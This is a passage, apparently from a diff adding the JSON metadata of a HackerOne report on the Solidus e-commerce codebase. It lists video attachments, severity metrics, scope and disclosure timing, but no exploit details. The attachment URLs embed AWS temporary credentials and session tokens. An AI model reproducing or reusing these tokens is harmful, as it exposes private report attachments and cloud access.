UdBIEVqt7zq%2FYaiOcLHj1NGnF%2BPML7QhtuT38pZNfqCjBik6%2FGvQytV9sIh%2B3nLk6Buscaw6tQbzGqMBtB2jwihRswBjEVPTRbpcbXttapFtOCnrZmfFF0WPRlCSfbrU5KGYcPM6eirAE5e7PNZOHE002n8cAML7YydgGOrIBQA6B5N7eqVCUD5rQCz634zNan8ShX3F085jiY9ma3rK0veGqLQj8mdaHym3CjLNQJlqEWdlMQiVqTOCyIhSU%2Fu6GlcnC0hcq9PuNMrbDKTUJqLVxEItGJLexqW5tdhuwftA8I9EyptgJOuW4pP80NwA2xsWPzGk0TiI2LoFfhFpplXFHnDbPWFIoTj3oaREWTWwHbxCRcv4poojPDBnms0eePoltARauDfhczHs587F56Q%3D%3D&X-Amz-SignedHeaders=host&X-Amz-Signature=841da1b31d97e1a852713a6b2b25ab4d6e1fae2911a19fa8dd40c8dca7eb2614",
+      "file_size": 4040896,
+      "type": "video/mp4",
+      "moderated": null
+    },
+    {
+      "id": 7210528,
+      "file_name": "5_solidus_r33_update_addresses_password_control_legacy.mp4",
+      "expiring_url": "https://hackerone-us-west-2-production-attachments.s3.us-west-2.amazonaws.com/y1j8royhn2za8irjbrd6e34wuc0e?response-content-disposition=attachment%3B%20filename%3D%225_solidus_r33_update_addresses_password_control_legacy.mp4%22%3B%20filename%2A%3DUTF-8%27%275_solidus_r33_update_addresses_password_control_legacy.mp4&response-content-type=video%2Fmp4&X-Amz-Algorithm=AWS4-HMAC-SHA256&X-Amz-Credential=ASIAQGK6FURQWOKJCKRI%2F20261204%2Fus-west-2%2Fs3%2Faws4_request&X-Amz-Date=20261204T085023Z&X-Amz-Expires=3600&X-Amz-Security-Token=IQoJb3JpZ2luX2VjELD%2F%2F%2F%2F%2F%2F%2F%2F%2F%2FwEaCXVzLXdlc3QtMiJGMEQCIBdlikCn7jaU2YZq2Ho5YOv6x6YwI1OTLJ8Yph5whUlBAiBQJNrqoCuR0N7YUg1RLnfkyDSrN7iXtgveImNcLB7bpiqxBQh5EAMaDDAxMzYxOTI3NDg0OSIMPtKP9X%2BR5TvmBa3pKo4Fi9%2FZzd%2B5Drc18eOnMagvXz1q8VH6AF5UTpAyIWIeyb%2B8lTTB1nStHBTPdvGu2c8R7JXbH37yX0PwIEjnheAeSSDlL75lpRDoolsD%2BsX32ctL1eXlBkW0n0frQPqXtgXh7FiWwiK%2BFhOziIgvkBLLz1kw%2BXSDSJSuKPgPl6NVZNWIfU%2BqalhAlaTde%2FZkJDrNuJCHP07MtC9%2BAcrj996U2Xl5GdFrxj2qsrD8iPAePU%2FAmHNEfHiV0x0oFfR0XBBPFKPLRrsE0TEt8qatUZLZWtxszeWkZzBGvyMnb5S0mR3M0isN0ZpUkaY1u4LOaJQIkPdhdOF%2B%2BXOaopHlgMAKLt6j7z6A88aFibYwt%2FzYxejvOWxE0qnP4wEjiMb9qgCHqsdItRkbApmWrrT%2BpJdbb3BHp8Q6MnCKL%2FSNPOgEIBJELHKZ%2FaRBXhQZWs8fdNkl68rKd8usN93plOM%2FBo%2B0AiWR5F%2FiPtofZClwkI2GpyoVY5iFYqeYPfH12c9OSVdXUt4FcWAXr5K11bs1jptd%2FG5OwUGDMYFeLMMgTmvhkCLruWTP3RGAq6IDyPiQ9nMZ9jaWh0L7TsFEFt6QUcJxJa0ceynhcGgIsUIj9LcOJ%2BHNnuiY%2F9WznKZepAPi%2BL7pOLa19O9FxaxqrUAivO284woxvrfd0n5d1ezvHbFTaA28PC%2Fzgn1nbuwFnOdYF%2BybGnIt4zpv4g6UdBIEVqt7zq%2FYaiOcLHj1NGnF%2BPML7QhtuT38pZNfqCjBik6%2FGvQytV9sIh%2B3nLk6Buscaw6tQbzGqMBtB2jwihRswBjEVPTRbpcbXttapFtOCnrZmfFF0WPRlCSfbrU5KGYcPM6eirAE5e7PNZOHE002n8cAML7YydgGOrIBQA6B5N7eqVCUD5rQCz634zNan8ShX3F085jiY9ma3rK0veGqLQj8mdaHym3CjLNQJlqEWdlMQiVqTOCyIhSU%2Fu6GlcnC0hcq9PuNMrbDKTUJqLVxEItGJLexqW5tdhuwftA8I9EyptgJOuW4pP80NwA2xsWPzGk0TiI2LoFfhFpplXFHnDbPWFIoTj3oaREWTWwHbxCRcv4poojPDBnms0eePoltARauDfhczHs587F56Q%3D%3D&X-Amz-SignedHeaders=host&X-Amz-Signature=4d58e4adef0fd7542393b8e86e4df5ab0c8520639fe9ceda9c6d89a887fc111e",
+      "file_size": 4264255,
+      "type": "video/mp4",
+      "moderated": null
+    }
+  ],
+  "allow_singular_disclosure_at": "2027-01-02T19:42:55.207Z",
+  "allow_singular_disclosure_after": 2544751.852096269,
+  "singular_disclosure_allowed": false,
+  "vote_count": 6,
+  "voters": [
+    "0xmo3gza",
+    "2026",
+    "mrjt",
+    "anka_1453",
+    "erenyeager94",
+    "aftershiftgames"
+  ],
+  "severity": {
+    "rating": "medium",
+    "score": 6.6,
+    "author_type": "User",
+    "metrics": {
+      "attack_vector": "network",
+      "attack_complexity": "high",
+      "privileges_required": "high",
+      "user_interaction": "none",
+      "scope": "unchanged",
+      "confidentiality": "high",
+      "integrity": "high",
+      "availability": "high"
+    }
+  },
+  "structured_scope": {
+    "databaseId": 30124,
+    "asset_type": "SOURCE_CODE",
+    "asset_identifier": "https://github.com/solidusio/solidus",
+    "max_severity": "critical"
+  },
+  "abilities": {
+    "assignable_team_members": [],
+    "assignable_team_member_groups": [],
+    "can_view_ave_report?": false
+  },
+  "is_exploit_agent_supported?": false,
+  "is_linear_agent_ui_supported?": false,
+  "summaries": [
+    {
+      "category": "team",
+      "can_view?": true,
+      "can_create?": false
+    },
+    {
+      "category": "researcher",
+      "can_view?": true,
+      "can_create?": false
+    }
+  ]
+}
